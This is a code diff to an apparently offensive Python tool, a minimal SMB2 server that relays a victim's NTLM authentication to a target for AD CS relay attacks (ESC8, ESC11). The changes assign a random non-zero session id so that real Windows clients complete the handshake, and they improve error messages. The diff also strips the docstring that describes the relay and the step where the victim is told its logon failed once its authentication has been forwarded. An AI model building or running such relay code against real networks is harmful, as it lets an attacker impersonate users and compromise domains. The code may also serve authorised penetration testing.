@@ -1,16 +1,6 @@
-"""A minimal SMB2 server that relays one victim's NTLM authentication onward (ESC8, ESC11).
-
-Only the three messages an authentication needs are answered: NEGOTIATE and the two
-SESSION_SETUP rounds. No share, tree connect or file operation is served, and the
-victim is told its logon failed once its authentication has been forwarded, so it stops
-rather than continuing into a session this server cannot provide.
-
-The NTLM messages are passed through byte for byte. Nothing is re-encoded, which is
-what keeps the client's message integrity code over the three messages valid.
-"""
-
 from __future__ import annotations
 
+import secrets
 import socket
 import struct
 import time
@@ -34,6 +24,8 @@ SESSION_BUFFER_OFFSET = 0x48
 NTLMSSP = b"NTLMSSP\0"
 NTLM_NEGOTIATE = b"\x01\0\0\0"
 NTLM_AUTHENTICATE = b"\x03\0\0\0"
+# Message-type byte (offset 8) to its name, for naming the one a victim actually sent.
+NTLM_MESSAGE_TYPES = {1: "NEGOTIATE", 2: "CHALLENGE", 3: "AUTHENTICATE"}
 # SPNEGO wrappers: a GSS-API InitialContextToken, or a bare NegTokenResp.
 ASN1_APPLICATION_CONSTRUCTED = 0x60
 ASN1_NEG_TOKEN_RESP = 0xA1
@@ -134,6 +126,7 @@ class SmbRelayListener:
     ) -> RelayedIdentity:
         negotiated = False
         challenged = False
+        session_id = 0
         while True:
             remaining = deadline - time.monotonic()
             if remaining <= 0:
@@ -166,14 +159,15 @@ class SmbRelayListener:
             token = _security_blob(packet)
             if not challenged:
                 challenge = target.challenge(_negotiate_message(token))
-                _send(connection, _challenge_response(packet, challenge))
+                session_id = _new_session_id()
+                _send(connection, _challenge_response(packet, challenge, session_id))
                 challenged = True
                 continue
             authenticate = _authenticate_message(token)
             identity = _identity(authenticate)
             target.complete(authenticate)
             # The victim's part is over; a logon failure stops it cleanly.
-            _send(connection, _error_response(packet, nt_errors.STATUS_LOGON_FAILURE))
+            _send(connection, _error_response(packet, nt_errors.STATUS_LOGON_FAILURE, session_id))
             return identity
 
 
@@ -202,23 +196,32 @@ def _send(connection: socket.socket, message: bytes) -> None:
     connection.sendall(struct.pack(">I", len(message) & 0x00FFFFFF) + message)
 
 
-def _response(packet: smb2.SMB2Packet, status: int) -> smb2.SMB2Packet:
+def _response(
+    packet: smb2.SMB2Packet, status: int, session_id: int | None = None
+) -> smb2.SMB2Packet:
     response = smb2.SMB2Packet()
     response["Flags"] = smb2.SMB2_FLAGS_SERVER_TO_REDIR
     response["Status"] = status
     response["CreditRequestResponse"] = 1
     response["Command"] = packet["Command"]
     response["MessageID"] = packet["MessageID"]
-    response["SessionID"] = packet["SessionID"]
+    # The server assigns the session at the challenge and both session-setup responses
+    # carry it; other responses just echo the request's id.
+    response["SessionID"] = packet["SessionID"] if session_id is None else session_id
     response["TreeID"] = 0
     return response
 
 
-def _error_response(packet: smb2.SMB2Packet, status: int) -> bytes:
-    response = _response(packet, status)
+def _error_response(packet: smb2.SMB2Packet, status: int, session_id: int | None = None) -> bytes:
+    response = _response(packet, status, session_id)
     # An SMB2 error response carries a nine-byte body with an empty variable part.
     response["Data"] = struct.pack("<HHI", 9, 0, 0) + b"\0"
     return bytes(response.getData())
+
+
+def _new_session_id() -> int:
+    """A non-zero SMB2 session id the client continues on; a real client rejects session 0."""
+    return secrets.randbits(63) + 1
 
 
 def _multi_protocol_response(message: bytes) -> bytes:
@@ -277,8 +280,13 @@ def _negotiate_data(message_id: int, dialect: int) -> bytes:
     return bytes(response.getData())
 
 
-def _challenge_response(packet: smb2.SMB2Packet, challenge: bytes) -> bytes:
-    """Hand the target's challenge back unchanged, asking the victim to continue."""
+def _challenge_response(packet: smb2.SMB2Packet, challenge: bytes, session_id: int) -> bytes:
+    """Hand the target's challenge back unchanged, asking the victim to continue.
+
+    The response carries the server-assigned, non-zero SessionID. A real SMB2 client
+    refuses to continue an authentication on session 0 and restarts the NTLM handshake
+    (MS-SMB2 3.3.5.5.3), which would strand the relay on a fresh NEGOTIATE.
+    """
     token = SPNEGO_NegTokenResp()
     token["NegState"] = ACCEPT_INCOMPLETE
     token["SupportedMech"] = MECH_NTLMSSP
@@ -287,7 +295,7 @@ def _challenge_response(packet: smb2.SMB2Packet, challenge: bytes) -> bytes:
     body["SecurityBufferOffset"] = SESSION_BUFFER_OFFSET
     body["Buffer"] = token.getData()
     body["SecurityBufferLength"] = len(body["Buffer"])
-    response = _response(packet, nt_errors.STATUS_MORE_PROCESSING_REQUIRED)
+    response = _response(packet, nt_errors.STATUS_MORE_PROCESSING_REQUIRED, session_id)
     response["Data"] = body
     return bytes(response.getData())
 
@@ -334,9 +342,21 @@ def _unwrap(blob: bytes, structure: type, field: str) -> bytes:
         ) from exc
 
 
+def _ntlm_message_type(message: bytes) -> str:
+    """Name the NTLMSSP message at offset 8, so a mismatch says what actually arrived."""
+    if len(message) < 12:
+        return "a truncated NTLM message"
+    code = struct.unpack("<I", message[8:12])[0]
+    return f"NTLM {NTLM_MESSAGE_TYPES[code]}" if code in NTLM_MESSAGE_TYPES else f"NTLM type {code}"
+
+
 def _checked(message: bytes, kind: bytes, name: str) -> bytes:
-    if not message.startswith(NTLMSSP) or message[8:12] != kind:
+    if not message.startswith(NTLMSSP):
         raise TransportError(f"The victim's token is not an NTLM {name} message")
+    if message[8:12] != kind:
+        raise TransportError(
+            f"The victim sent {_ntlm_message_type(message)} where an NTLM {name} was expected"
+        )
     return message
 
 
